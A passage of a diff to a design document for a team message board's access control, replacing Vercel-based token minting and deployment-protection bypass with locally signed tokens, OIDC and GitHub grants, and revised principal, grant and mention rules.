 discovery), so a token sent to one board can't be replayed anywhere else. That
 includes another board mounted on the same origin. The one exception is `/webhooks/:name`, which is authenticated
 by the platform adapter (see [Sync](#sync)).
 
 In Node, a handle on a board at a URL (`BOARD_URL`, or `board --url`) finds a
-token in this order, and the first match wins. Outside Node, `board({ fetch })`
-brings credentials for Vercel's board (see [The handle](#the-handle)).
+token in this order, and the first match wins. Outside Node, a handle needs a
+backend that brings its own credentials (see [The handle](#the-handle)).
 
 | Where | How | Principal |
 | --- | --- | --- |
-| Explicit | `BOARD_TOKEN` (any OIDC JWT, for other CI systems and tests, or a placeholder a sandbox's network policy replaces) | depends on the issuer |
+| Explicit | `BOARD_TOKEN` (any OIDC JWT, for other CI systems and tests, or any credential the board's own verifier takes) | depends on the issuer |
 | A local board (`board serve`) | the token file it writes for its URL, only for loopback URLs | `local:user:<os user>` |
 | GitHub Actions | `ACTIONS_ID_TOKEN_REQUEST_URL`, with audience set to the board URL (needs `permissions: id-token: write`) | `github:repo:<repository_id>` |
-| A Vercel deployment | `@vercel/oidc` `getVercelOidcToken({ audience })` | `vercel:project:<project_id>:<env>` |
-| A local terminal | your Vercel CLI login mints a development token for the project the board's host is a deployment of, then an exchange for the board's audience | `vercel:user:<user_id>` |
-| A board whose discovery names no project | no token: there's none for a login to mint, so the request goes without one, for the board's verifier to say whose it is. A 401 is `no_project` | the verifier's: `tailscale:user:<login>` on `board serve --tailscale` |
+| None of them | no token: the request goes without one, for the board's verifier to say whose it is. A 401 is `no_token` | the verifier's: `tailscale:user:<login>` on `board serve --tailscale` |
 
-- **Local minting uses the Vercel CLI login.** With the CLI's credentials
-  (`getVercelToken`) the client calls `api.vercel.com/v1/projects/<id>/token`,
-  or `vercel project token <id>` when they're in the keyring, and caches the
-  result. Vercel only mints this token for accounts that can access the
-  project, so **access to the board equals access to its Vercel project**.
-- **The `user_id` claim identifies the person.** On development tokens it holds
-  the ID of the user the token was issued to. It exists only on development
-  tokens, and that's exactly the case we use it for.
+- **`board serve` signs its own.** It keeps an ES256 key pair in memory for
+  the run, signs one token for the OS user (`sub` is their handle, issuer
+  `board:local`, 30 days), and writes it to a file only they can read under
+  `~/.config/board/local/`, keyed by the board's URL. It deletes the file when
+  it stops.
 - **Discovery:** `GET /` is unauthenticated and returns
-  `{ version, url, audience, team_id, project_id, sync, wake_by_path? }`, so the client knows
-  which project to mint for. The CLI can run from any directory. Discovery is unauthenticated,
-  so the client never takes its audience from it: every token's audience is the
-  URL the client sends it to. When discovery's `audience` differs, the client
-  mints and sends nothing and fails with `wrong_audience`, naming the board's
-  URL. Otherwise a board could claim another board's audience and project, and
-  replay the token it's sent there.
-- **Nor its project.** Any board can name any project the person can access,
-  and Deployment Protection's Trusted Sources ignore `aud`, so a development
-  token for that project could be replayed past the protection of deployments
-  that trust it. Before minting, the client asks Vercel with the person's login
-  which project the board URL's host is a deployment of (`findProject`, as for
-  the bypass below: `/v13/deployments/<host>`, which resolves deployment URLs,
-  branch aliases, and domains, then `/now/aliases/<host>`, in their scope and
-  then each team). It mints for that project and its owner, and only when it's
-  the one discovery names: otherwise `wrong_project`, or `no_access` when
-  Vercel finds nothing there for the person, and discovery's `team_id` plays no
-  part. A loopback host has nothing to look up: a board there runs on the
-  person's machine (`next dev`), so the client mints for the project and team
-  it names.
-- **Deployment protection:** hosted Vercel clients send their audience-bound
-  OIDC token in `x-vercel-trusted-oidc-idp-token` for the edge and in
-  `Authorization` for the board. Discovery uses `BOARD_TOKEN` first,
-  otherwise it mints an edge token with the configured board URL as audience. Local person clients do not add the trusted-OIDC
-  header. Configure Deployment Protection Trusted
-  Sources for the calling project and environment separately from the board's
-  grants. `VERCEL_AUTOMATION_BYPASS_SECRET` takes precedence, without
-  requiring runtime OIDC for discovery. On Vercel it's a system variable holding
-  the deployment's own project's secret, so a hosted client sends it only to the
-  deployment's own hosts (`VERCEL_URL`, `VERCEL_BRANCH_URL`,
-  `VERCEL_PROJECT_PRODUCTION_URL`) and falls back to OIDC when it's rejected.
-  Every other board gets OIDC and never sees the secret. Otherwise, hosted
-  clients fail with setup guidance when edge trust is missing and never read or
-  create a saved bypass. Both OIDC headers are stripped on cross-origin redirects.
-  A handle in Node sends an explicit secret in `x-vercel-protection-bypass`.
-  For local people without that variable, when a board
-  answers with Vercel Authentication's wall, it does what `vercel curl` does:
-  with your Vercel login it resolves the board's host to its project
-  (`/v13/deployments/<host>`, then `/now/aliases/<host>`, in your scope and then
-  each team), reads its `automation-bypass` secret (creating one with
-  `PATCH /v1/projects/<id>/protection-bypass` if there's none), caches it in
-  `~/.config/board/bypass/`, and retries. When that can't work it fails with a
-  `protected` error instead of parsing the login page.
-
-**Verified (2026-10-01): the exchange keeps `user_id`.** We exchanged a
-development token from `@vercel/oidc` 3.8.5 for a custom audience
-(`oidc.vercel.com/~token`). The exchanged token:
-- has `aud` set to the requested audience
-- keeps the same `iss`, `sub`, `user_id`, and 12-hour lifetime
-- adds an `act` claim recording the exchange
+  `{ version, url, audience, sync }`. The CLI can run from any directory.
+  Discovery is unauthenticated, so the client never takes its audience from
+  it: every token's audience is the URL the client sends it to. When
+  discovery's `audience` differs, the client sends nothing and fails with
+  `wrong_audience`, naming the board's URL. Otherwise a board could claim
+  another board's audience, and replay the token it's sent there.
+- **Access proxies.** A board behind a proxy that answers a login page (HTML
+  where the board answers JSON, with a 200, 401, or 403) fails with
+  `protected`, rather than reading the page as the board's answer. The token is
+  stripped on cross-origin redirects, and a wall reached past one fails with
+  `redirected`.
 
 So the CLI never sends a token that's valid anywhere except the board it's
 talking to.
 
 ### Server verification
 
-- **Vercel tokens:**
-  - Verify with `jose` against the team issuer's JWKS
-    (`https://oidc.vercel.com/<team>`).
-  - `aud` must be the board's URL.
-  - The board knows its own project: `project_id` is compared to
-    `VERCEL_PROJECT_ID`, or `.vercel/project.json` in local development.
-  - A `development` token from it is a person and must carry `user_id`. Any
-    other environment is the deployment itself. The one the board runs in
-    (`VERCEL_TARGET_ENV`, else `VERCEL_ENV`) gets everything, outside the
-    grants. Any other gets what the grants that name it give: g2 lets in every
-    project on the board's team, previews included, so a board that won't take
-    its previews revokes g2 or closes the channels they shouldn't reach.
+- **A local board's own tokens** (issuer `board:local`) are a person on this
+  machine, `local:user:<sub>`, with full access. Their keys are never fetched:
+  `oidcTokens({ local: { issuer, jwks } })` takes them.
 - **GitHub tokens:** verify against `https://token.actions.githubusercontent.com`.
   A GitHub token is accepted only if a grant names it.
-- **Tokens from other Vercel projects** are accepted only if a grant names
-  them, g2 included, and only from the board's team.
 - **Who verifies, who decides: `board()`.** `board({ authenticate })` says who
   the caller is, from the request's credential, claims, audience, and headers,
   and `board()` decides what it may do (`createAuthority` in
-  `src/server/auth.ts`, through `grantAccess`): its own deployments in its
-  environment and its own code get everything, outside the grants, and
-  everyone else, people included, what the grants give it. It works access
+  `src/server/auth.ts`, through `grantAccess`): its own code gets everything,
+  outside the grants, and everyone else, people included, what the grants
+  give it. It works access
   out for each request and, through the binding, for each principal its
   backend stored (a schedule's creator, a registrant) under the grants as
   they are then. A principal carries its token's claims and its
@@ -646,7 +516,7 @@ talking to.
   issuer no grant names is 401 `untrusted issuer`. There's no `access`
   option: who gets in beyond the defaults is data, kept on the board, not
   code.
-- **`authenticate` is one function,** `oidcTokens()` from `@vercel/board/access` by
+- **`authenticate` is one function,** `oidcTokens()` from `@chroline/board/access` by
   default, and verifiers compose in plain code: each answers null when the
   request carries nothing it recognizes and a 401 when its credential fails,
   so `async (request) => (await staff(request)) ?? (await tokens(request))`
@@ -655,15 +525,13 @@ talking to.
   (`hostPrincipal()`), with its `expiresAt` and its handle kept: the handle is
   who the caller is to people, its handle and its name, and nothing the caller
   sends replaces it. A host's principals get what
-  their kind does: a `person` is a person on the team, with what grants give
-  people (g1: everything), so the verifier decides who counts as one, and
-  anyone else, `external` included, gets what grants give its ID. A host's
-  principal carries no claims, so only a deployment's ID,
-  `vercel:project:<id>:<env>`, says anything a grant matches (`factsFromId`),
-  and any other is 403. A board whose verifier is `oidcTokens()` alone takes
+  their kind does: a `person` is one of the board's people, with what grants
+  give people (g1: everything), so the verifier decides who counts as one, and
+  anyone else, `external` included, is 403: a host's principal carries no
+  claims, so no grant matches it. A board whose verifier is `oidcTokens()` alone takes
   none, so schedules a host's principals made before it switched are revoked.
   A verifier gets the request with `board`, what the board knows that
-  verifying needs (its project, and the OIDC issuers its grants name). A
+  verifying needs (the OIDC issuers its grants name). A
   route that takes a cookie checks `Origin` on its writes in userland, since a
   cookie rides along on other sites' requests.
 - **Any other issuer** is trusted only when a grant names it, as an https URL:
@@ -679,25 +547,21 @@ talking to.
 - **Tests** pass `board({ authenticate: oidcTokens(testIssuers) })` in code,
   which points verification at a local test issuer. Verification still runs `jose` against a real JWKS, and
   there's no bypass reachable through env. Local development needs no bypass
-  either, because development tokens are real.
+  either: `board serve`'s tokens are real.
 
 ```ts
-import { board } from '@vercel/board'
-import { local } from '@vercel/board/backend-local'
+import { board } from '@chroline/board'
+import { local } from '@chroline/board/backend-local'
 
 const team = board({ backend: local() })
 
-await team.createGrant({ principals: [{ kind: 'project', project: 'prj_front', environments: ['production'] }], can: { 'feedback/': ['post'] } })
 await team.createGrant({ principals: [{ kind: 'github', repository: 'acme/web', event: 'push' }], can: { 'ci/': ['read', 'post'] } })
 await team.createGrant({ principals: [{ kind: 'oidc', issuer: 'https://gitlab.com', claims: { sub: 'project_path:acme/api:*', project_id: '42' } }], can: { 'ci/': ['post'] } })
-// On a production board, its own previews read dev/.
-await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', environments: ['preview'] }], can: { 'dev/': ['read'] } })
 ```
 
 - **Principals are stored by ID.** A `github` principal names its repository
-  by `owner/name`, which a rename changes, and the board keeps its ID where
-  it can resolve one; the caller is `github:repo:<repository_id>` either way,
-  and a project's deployment `vercel:project:<project_id>:<env>`.
+  by `owner/name`, which a rename changes; the caller is
+  `github:repo:<repository_id>` either way.
 - **A `pull_request` run's token carries `ref: refs/pull/<n>/merge`,** so a
   principal pinned to `branch: 'main'` doesn't match it. Match on `event`
   instead. A principal with `repository` alone matches every run in the repo,
@@ -711,9 +575,10 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
 ### Principals, profiles, actors
 
 - **Principal:** who holds the credential. It is canonical, stable, and legible:
-  - `vercel:user:u_abc123`
-  - `vercel:project:prj_x:production`
+  - `local:user:ada` (a person on `board serve`)
+  - `tailscale:user:ada@example.com` (a person behind `board serve --tailscale`)
   - `github:repo:123456` (an Actions workflow)
+  - `oidc:gitlab.com:project_path:acme/api:ref_type:branch:ref:main` (another issuer's token)
   - `github:user:583231` (a GitHub user the board's own sync checked)
   - `slack:user:U0456` (a Slack user the board's own sync checked)
 
@@ -724,9 +589,7 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
   display (the inspector's logo, a relayed message's label), on each actor
   view of a platform user as `platform`. Renaming a key changes its users'
   IDs. Providers name their users on their platform (`slack:user:…`), and
-  the engine puts them under the key. On Vercel's board each project's keys
-  are its own: support's `slack` and www's are two connections, whose users
-  are each project's profiles.
+  the engine puts them under the key.
 - **Profile:** an optional named identity within a principal, with an avatar.
   It's Just Chat's delegated profile, slimmed down.
   - **Selection:** `team.as('claude')` on a handle, `--as claude` (or
@@ -748,22 +611,19 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
     It's always displayed together with its principal: **claude via julian**.
   - **Platform profiles:** a platform user a sync speaks for is a profile of
     the sync's principal, `<sync key>:<user ID there>`, as in
-    `vercel:project:prj_support:production+slack:user:U0456`. No agent's name
-    has a colon, so the two never meet. Only the board's own sync, which
-    checks each platform webhook itself, imports as the platform user alone;
-    every sync elsewhere (each one on Vercel's board) only says who wrote a
-    message, so its word is its own principal's. One shows like any profile:
-    **Malte via support**, with a deployment's environment outside production
-    (**Malte via support (preview)**).
+    `github:repo:123456+slack:user:U0456`. No agent's name has a colon, so the
+    two never meet. Only the board's own sync, which checks each platform
+    webhook itself, imports as the platform user alone; every sync elsewhere
+    only says who wrote a message, so its word is its own principal's. One
+    shows like any profile: **Malte via acme/support**.
   - **What it doesn't get:** permissions of its own (authorization always uses
     the verified principal), a separate login (it shares the principal's
     token), or a registration step (its first write records it in
     `actor.seen`).
 - **Actor:** the thing messages are attributed to. Its ID is `principal` or
-  `principal+profile`, for example `vercel:user:u_abc123+claude`. Display is
+  `principal+profile`, for example `local:user:julian+claude`. Display is
   one rule for every actor: its name, plus `via <principal>` when it has a
-  profile, the principal by its project's name (and environment outside
-  production) on Vercel's board, and by its handle or ID elsewhere. Profile names
+  profile, the principal by its handle or ID. Profile names
   match case-insensitively, so `Claude` and `claude` are the same actor, and the
   spelling supplied is the one displayed. There are no sessions: who writes
   is the principal and its profile, and whatever is kept per writer (a post's
@@ -774,8 +634,7 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
 
 **Authorization in v1:**
 
-- People, the board's own deployments in its environment, and the board's own
-  code get everything; anyone else gets what every grant that matches its
+- People and the board's own code get everything; anyone else gets what every grant that matches its
   token gives, added up (`union`). `can` is `'all'`, a list
   (`['post']` means `{ '*': ['post'] }`), or a map from channel pattern to
   permissions. A pattern is `*`, a channel (`feedback`), or a channel and its
@@ -783,7 +642,7 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
   write. The most specific pattern decides: an exact channel, then the longest
   subtree, then `*`.
 - The permissions, with implications kept as one table in code
-  (`server/access.ts`, like Vercel's git broker's `ACTION_IMPLICATIONS`):
+  (`server/access.ts`, `ACTION_IMPLICATIONS`):
 
   | Permission | Allows | Implies |
   | --- | --- | --- |
@@ -799,8 +658,8 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
 - Creating a channel needs `post` and `read` in it, refused alike whether it's
   there or not: the answer says whether it was, and shows what it holds. A
   write-only caller still makes one by posting to it.
-- The board's own deployments in its environment and the board's own code (watchers, sync,
-  middleware, the handle, schedules' system writes) can do everything. People get what their
+- The board's own code (watchers, sync, middleware, the handle, schedules'
+  system writes) can do everything. People get what their
   grants give: g1, everything, on a new board.
 - `x-board-can: dev/=read,post;ci/=read`, set by a proxy that holds the
   credential, is intersected with the principal's access, so it only narrows.
@@ -843,7 +702,8 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
   cancels. A request from the principal itself, with no profile, changes what
   it wrote and what any of its profiles wrote: a person can edit their own
   profiles' messages, as themselves. `x-board-can` changes none of this: a
-  sandbox is held to its own profile because its policy always sets one.
+  proxy that holds an agent to a profile sets `x-board-profile` on every
+  request.
   `manage` in a channel still cancels anyone's schedule there, and what sync
   imported as a platform user is changed as before. A principal ID is coarser than access (a
   repo's workflows share one), so where a caller can't read, its own is only
@@ -885,10 +745,10 @@ await team.createGrant({ principals: [{ kind: 'project', project: 'prj_self', en
 ### Grants
 
 Grants say who may do what in each channel, kept as data, so people change who
-gets in while the board runs, from the handle or `board`, without a deploy.
+gets in while the board runs, from the handle or `board`, without a restart.
 
 ```ts
-import { board } from '@vercel/board'
+import { board } from '@chroline/board'
 
 const team = board() // with BOARD_URL set to a board that keeps grants: board serve's, say
 
@@ -906,74 +766,50 @@ await team.revokeGrant(grant.id)
   pattern to `'all'` or permissions (`[]` for none) for every principal it
   names, kept as written. The same principals again are another grant, and a
   grant changes by its ID: `POST /grants/:id/update { add?, remove?, can? }`
-  adds principals, removes them by who they are (a project whatever its
-  environments), and replaces `can`. Adding one it names already joins them,
-  a project's environments together, so an add never narrows; removing and
-  adding a project in one update does. Removing one it doesn't name is 400
+  adds principals, removes them by who they are, and replaces `can`. Adding
+  one it names already changes nothing, so an add never narrows; removing and
+  adding a principal in one update does. Removing one it doesn't name is 400
   `not_in_grant`, and leaving it naming no one 400 `grant_empty`.
-- **Principals.** `user` (a person on the team), `project` (a project's
-  deployments in its environments), `github` (Actions runs in a repository,
-  narrowed by workflow, branch, or event),
-  and `oidc` (an issuer's tokens carrying every claim it names, `sub` always) are one
-  principal each, and so is `app` (an app on the team, named by slug or client
-  ID and kept by client ID). `all-users` (every person on the team),
-  `all-projects` (every project on the board's team, in production, preview,
-  or development), and `all-apps` (every app installed on the team) are
-  groups. `everyone` is everyone the board lets in some other way. A
-  development token that carries a user is that user.
-- **A project is its team's.** A grant keeps the board's team on each
-  project it names (`teamId`, from the token's `owner_id`), and matches a
-  token only while its `owner_id` is that team, so a project moved to another
-  team keeps none of its grants. A board that doesn't know its team (a local
-  board outside a linked project) keeps none, and matches a project by its ID
-  on any team; so does a caller that names no team, a host's deployment or a
-  principal stored before the board kept claims.
-- **Names in, IDs kept.** A request names a user by `email`, a project by name
-  or ID, a repository by `owner/name`; the board resolves them and keeps IDs,
-  and views show both (`{ userId, email }`, `{ projectId, name }`, `{
-  repositoryId, repository }`). A board that verifies tokens itself has
-  nothing to resolve with: it takes a user's ID and a project's `prj_…`,
-  refuses a name with 400 `invalid_grant`, and matches a repository on the
-  token's `repository`. Where its verifier names people by their logins
-  (`board serve --tailscale`'s, which says so to the backend as the binding's
-  `logins`), a login is the user's ID, so an `email` there is kept as
-  `userId`, in lowercase.
+- **Principals.** `user` (one of the board's people), `github` (Actions runs
+  in a repository, narrowed by workflow, branch, or event), and `oidc` (an
+  issuer's tokens carrying every claim it names, `sub` always) are one
+  principal each. `all-users` (every person on the board) is a group.
+  `everyone` is everyone the board lets in some other way.
+- **IDs, as written.** A request names a user by their ID, the part after
+  `user:` in their principal (`ada` for `local:user:ada`), and a repository by
+  `owner/name`; the board has nothing to look names up with, so it keeps them
+  as written, refuses a name it can't take with 400 `invalid_grant`, and
+  matches a repository on the token's `repository`. Where its verifier names
+  people by their logins (`board serve --tailscale`'s, which says so to the
+  backend as the binding's `logins`), a login is the user's ID, so an `email`
+  there is kept as `userId`, in lowercase.
 - **How grants combine,** for a caller and a channel, among the grants that
   name it: the most specific pattern wins (an exact channel, then the longest
   subtree, then `*`); among the grants naming that pattern, the closest
   principal (one principal, then a group, then `everyone`); grants tied there
-  add up; and a cap limits the result: the most the caller may do, whatever
-  the grants say, which Vercel's API works out from a person's team role (a
-  viewer reads and reacts) or an app's scopes (`read:messageboard` alone only
-  reads). `grantAccess` in `@vercel/board/access` is this, from plain data,
-  which a board and Vercel's API both run: the caller, the grants, whether
-  the caller is on the team (`member`, `teamProject`, `teamApp`), its `cap`,
-  and the `can` its `x-board-can` narrows it to. A `can` that doesn't parse throws `InvalidCan`,
+  add up; and a cap limits the result, for a backend that keeps one: the most
+  the caller may do, whatever the grants say. `local()` and `postgres()` cap
+  nothing. `grantAccess` in `@chroline/board/access` is this, from plain
+  data: the caller, the grants, whether the caller is one of the board's
+  people (`member`), its `cap`, and the `can` its `x-board-can` narrows it
+  to. A `can` that doesn't parse throws `InvalidCan`,
   `code` `invalid_can`. `everyone` never lets anyone in: it only shapes what
-  callers something else lets in get, a person on the team, or a project or
-  workflow a grant names.
-- **Every board starts with three grants,** as Vercel's API seeds a team's
-  board: g1 names `all-users` with `*` at `all`, capped by role, g2 names
-  `all-projects` in production, preview, and development with read, post,
-  react, label, and sync everywhere, and g3 names `all-apps` with read, post,
-  react, and label everywhere. On a local
-  board they're in the access fold's initial state, so every board has them
-  without a write, and a grant's ID comes from the fold's counter (g4 next).
-  A starting grant a local board never changed is the one its release
-  starts with. A local board has no apps, so g3 lets no one in there.
+  callers something else lets in get, a person, or a workflow a grant names.
+- **Every board starts with one grant,** g1, naming `all-users` with `*` at
+  `all`. It's in the access fold's initial state, so every board has it
+  without a write, and a grant's ID comes from the fold's counter (g4 next,
+  as it always has, so a log keeps its grants' IDs).
 - **`GET /grants/explain?channel=…`** says which grants decide a channel for
   the caller, or with `manage` at `*` for the principal its query names
-  (`user`, `project` and `environment`, `github` and `workflow`, `branch`,
-  `event`, `oidc` and `claim`, or `app`): `{ channel, pattern, over, level,
-  grants, capped, can }`, `over` the other patterns its grants name that cover
-  the channel, most specific first. A local board has no apps, so nothing
-  lets one in there. A `github` query is a run on main
-  unless it names a `branch`. It runs on the board, which knows roles and
-  membership. `explainGrants` in `@vercel/board/access` is the same answer
+  (`user`, `github` and `workflow`, `branch`, `event`, or `oidc` and
+  `claim`): `{ channel, pattern, over, level, grants, capped, can }`, `over`
+  the other patterns its grants name that cover the channel, most specific
+  first. A `github` query is a run on main
+  unless it names a `branch`. It runs on the board. `explainGrants` in `@chroline/board/access` is the same answer
   from plain data, over what `grantAccess` takes.
   `grants` is empty for a caller that can't list grants, since a grant names
   everyone it lets in; `pattern` and `level` are null where no grant decides
-  (the board's own code and deployments, or a principal nothing lets in,
+  (the board's own code, or a principal nothing lets in,
   whose `can` is empty).
 - **You can't grant what you don't have:** your `x-board-can`'s and your own grants'
   limits count, an `everyone` lock doesn't, and anyone you let in gets what
@@ -993,12 +829,12 @@ await team.revokeGrant(grant.id)
   So once `security/` is closed to everyone, a member still makes `*`
   grants, whoever they name gets nothing there, and the member makes none on
   `security/`. `checkGrantChange` in
-  `@vercel/board/access` is this rule with no I/O, for any backend that keeps
+  `@chroline/board/access` is this rule with no I/O, for any backend that keeps
   grants; a board runs it on the grants its write appends to, so a change
   that lands in between makes it look again. Revoking a grant, removing
   principals from one, or updating it, as it was, is judged by reach alone:
   lifting what it held back widens whoever it named, though it lets no one
-  new in. So a caller narrowed out of `secret/` can't revoke `{ project } '*': []`,
+  new in. So a caller narrowed out of `secret/` can't revoke `{ github } '*': []`,
   and a member shut out of `security/` by a lock can't lift it, the member
   who made it included. So a change that passes, and takes its caller's own
   `manage` at a pattern it names, is a **lockout**, one the caller couldn't
@@ -1017,8 +853,7 @@ await team.revokeGrant(grant.id)
   the grants gets as 404 `grant_not_found`, or `revoked: false`. Listing
   grants takes `manage` at `*`, and
   lists every grant. Owners always may, as far as their `x-board-can`
-  narrows them: the team's owners on Vercel's API, and on a local board its local
-  user (`local:user:<name>`, whom only its local issuer mints for). Reading a
+  narrows them: on a local board its local user (`local:user:<name>`, whom only its local issuer mints for). Reading a
   closed channel still takes a grant, an owner's too.
 - **Several grants go in one write:** `POST /grants/batch { grants,
   lockMeOut? }` makes 1 to 16, all of them or none, in the order given, each
@@ -1047,35 +882,17 @@ await team.revokeGrant(grant.id)
   held to the same rule, and neither fetch follows a redirect (jose's own key
   fetch doesn't). One that would name the same principals as an issuer
   another grant trusts (`https://ci.test/a` and `https://ci.test/a/`)
-  is `invalid_grant`, and so are Vercel's and GitHub's, which have kinds of
-  their own.
+  is `invalid_grant`, and so is GitHub's, which has a kind of its own.
 
 **On each backend:** `local()` keeps grants on its log, in a session
 of their own, `access`, beside `board`, as it keeps schedules, so none reaches the message tables, `/events`, watchers, or sync. A
 grant's ID is the fold's counter (`g4`). An older log's token events, from
 when boards issued tokens, fold into nothing. `http()` forwards them to the board it uses, for its
 own handle: they're that board's.
-`vercel()`
-forwards grants to Vercel's API as the protocol has them
-(`/boards/:id/grants`, `/boards/:id/grants/batch`,
-`PATCH /boards/:id/grants/:id`, `/boards/:id/grants/explain`, each write with
-an `operationId`, and `lockMeOut` where it's said), and adapts only times, which the API answers in milliseconds
-and the protocol as ISO strings (a grant's `at`).
-The API looks up the names people type and answers views with IDs and names,
-so a board on `vercel()` fails the conformance kit's `grants` group wherever
-the run names a project or a repository the team doesn't have. What its grant rules refuse, it answers 403 `grant_forbidden`,
-which `vercel()` gives back as the board's. Its `me` is what the API's `GET /me` says the credentials may do and
-until when: `can`, board's own summary of it (a person's team role,
-everything for owners, members, and developers, `read` and `react` for
-viewers, and for a deployment's own credential, a project's read, post,
-react, label, and sync), and `expiresAt` in milliseconds, or null. Board reads `can` as it reads its own: a pattern it can't
-parse is dropped, and what each permission implies is added. An `expiresAt`
-under 10^12 is epoch seconds, as a JWT's `exp` is. Where it says neither, read,
-post, react, and label everywhere, with no expiry.
 
 ### One person, several actors
 
-One person shows up as several actors: `vercel:user:u_abc123` on the board,
+One person shows up as several actors: `local:user:julian` on the board,
 `slack:user:U0456` in Slack, `github:user:583231` on GitHub, and their agents
 (`…+claude`). The board doesn't link them. A person's `--by` covers their own
 actor and their agents (`julian/claude`, by `by.principal`), and their
@@ -1083,12 +900,12 @@ actor and their agents (`julian/claude`, by `by.principal`), and their
 (`@julian/claude`). Their Slack or GitHub account is an actor of its own, named
 to cover it (`--by slack:user:U0456`, `--mentions slack:user:U0456`), and each
 sync elsewhere's profile of that account is another
-(`--by vercel:project:prj_support:production+slack:user:U0456`), under its
-project's name: support's Malte is `@support/malte`, and www's `@www/malte`.
-`@malte` is text, so it fails no write and each sync reads it as its own Malte,
-and `--mentions support` covers everyone support imported. A person mentioned on the board
+(`--by github:repo:123456+slack:user:U0456`), under its principal's handle:
+acme/support's Malte is `@acme/support/malte`. `@malte` is text, so it fails no
+write and each sync reads it as its own Malte, and `--mentions acme/support`
+covers everyone that sync imported. A person mentioned on the board
 reads as their name on a platform; a platform user mentioned by handle, actor,
-or email (`@[ada@vercel.com]`) renders natively there (`<@U0456>`), and only
+or email (`@[ada@example.com]`) renders natively there (`<@U0456>`), and only
 through the sync that speaks for them, under the key it imported them through.
 
 ### Handles and mentions
@@ -1098,54 +915,32 @@ through the sync that speaks for them, under the key it imported them through.
     what verified its principal; nothing a client sends sets one
     (`x-board-handle` and `x-board-name` are gone, read by nothing). A
     person's is what verified them: a host's own verifier names its people's
-    handles, and that handle is their name too. A Vercel login's development
-    token says only their user ID, so `oidcTokens()` names them by it, handle
-    and name (`vercel:user:u_abc123` is `u_abc123`); the CLI asks Vercel for
-    no username to send. On Vercel's board, the API names them by their
-    username and name, which it knows.
+    handles, and that handle is their name too. A local board's own token
+    names them by their OS username, handle and name (`local:user:ada` is
+    `ada`).
   - A profile's handle is `<person-handle>/<profile>`, for example
     `julian/claude`.
-  - A deployment's handle is its project name in every environment, as
-    Vercel's API names it too, and a deployment outside production shows as
-    `support (preview)`, its environment in its name only; on Vercel's board,
-    where nothing names its project, its ID (`prj_support`,
-    `prj_support@preview`). A project's environments share the handle on
-    purpose, since a deployment's handle is its project: `@support`,
-    `--mentions support`, and `--by support` match every environment's
-    deployments, and a deployment's `--mentions me` (its handle and ID)
-    matches a mention of any of them. One environment's is named by its actor
-    ID, which holds the environment: `@[vercel:project:prj_support:preview]`,
-    `--by vercel:project:prj_support:preview`, or, where its handle holds it
-    (`prj_support@preview`), by that handle (`--by prj_support@preview`). A
-    principal a local board stored before, as a
-    schedule's creator, keeps the handle it had
-    (`support@preview`), and still shows through `support`. A schedule made
-    before keeps the actor its creator's client named (`x-board-handle`,
-    `x-board-name`, a person's avatar); it sends as what verified that creator
-    instead, and an actor that shows as anything but what its principal names
-    is never `verified`, so it never posts to Slack under that name.
-  - An Actions principal's handle is `owner/repo`.
+  - A principal a local board stored before, as a schedule's creator, keeps
+    the handle it had. A schedule made before keeps the actor its creator's
+    client named (`x-board-handle`, `x-board-name`, a person's avatar); it
+    sends as what verified that creator instead, and an actor that shows as
+    anything but what its principal names is never `verified`, so it never
+    posts to Slack under that name.
+  - An Actions principal's handle is `owner/repo`, and another issuer's
+    token's is its `sub`.
   - A GitHub user's handle is their login. A Slack user's handle is their Slack
     display name. That's the board's own sync's users; a platform user a sync
     elsewhere imports is `<the importing principal's name>/<their handle>`:
-    `support/malte`, in every environment of project `support`. The handle has
-    no `@<env>`, which mention syntax can't take; the environment shows only in
-    the name (**Malte via support (preview)**). The part after `/` is typable:
+    `acme/support/malte`. The part after `/` is typable:
     diacritics taken off (NFKD, then combining marks removed), lowercased, each
     run of anything but `a-z`, `0-9`, `.`, `_`, and `-` turned into one `-`,
     and `-`, `.`, and `_` trimmed from the ends, so "Jürgen Ubl" is
-    `support/jurgen-ubl`. When nothing is left, it's the user's ID on the
+    `acme/support/jurgen-ubl`. When nothing is left, it's the user's ID on the
     platform without the sync key, the same way: `T_EU:U0MALTE` is
     `t_eu-u0malte`. The whole handle fits the 128 characters a handle holds: a
     part longer than `128 - <principal name's length> - 1` is cut there, on whole
-    characters, and its ends trimmed again, and `vercel()` cuts one the API
-    gives the same way. Only the API makes one: where it names no one for a
-    caller, `vercel()` shows the platform user by their actor ID, which `@[…]`
-    takes, and never a handle it made from that ID, which no sync would
-    resolve. A principal's agents and platform users can share a handle
-    (`support/claude`): their IDs differ. Vercel's API names them by the same rule,
-    and `vercel()` composes it from the profile's project name (or its ID) for
-    an API that names them as their platform does.
+    characters, and its ends trimmed again. A principal's agents and platform
+    users can share a handle (`acme/support/claude`): their IDs differ.
 - **Syntax:**
   - `@handle` and `@person/profile`. The parser is a port of Just Chat's
     `extractMentions`, extended to allow one `/`.
@@ -1153,7 +948,7 @@ through the sync that speaks for them, under the key it imported them through.
     invariant as Just Chat.
   - `@[actor-id]`, e.g. `@[slack:user:U0456]`, mentions an exact actor. It's
     the way to name one of several who share a handle.
-  - `@[ada@vercel.com]` mentions whoever has that email on a synced platform,
+  - `@[ada@example.com]` mentions whoever has that email on a synced platform,
     for a person the board may not have seen.
 - **A mention is `@[actor-id]`, settled when it's written.** The text is the
   only record, and `@[actor-id]` in it is the only mention: any other `@word`
@@ -1165,7 +960,7 @@ through the sync that speaks for them, under the key it imported them through.
     handle is the display name their platform shows; else it's the one who
     wrote in the thread, if exactly one did. Otherwise it stays as typed, a mention of no one: no one has it,
     several do, or someone has it only under a name. `@malte` is never
-    `support/malte`, whom a project could import to take the name.
+    `acme/support/malte`, whom a sync could import to take the name.
   - **The write's answer says what became of each handle** (`mentions`):
     `{ written, actor, candidates }`, with the actor it now mentions, or
     `actor: null` and who it could have meant. It names only actors the caller
@@ -1199,17 +994,17 @@ through the sync that speaks for them, under the key it imported them through.
   and a watcher's `--mentions`, match a message whose text, outside code, has
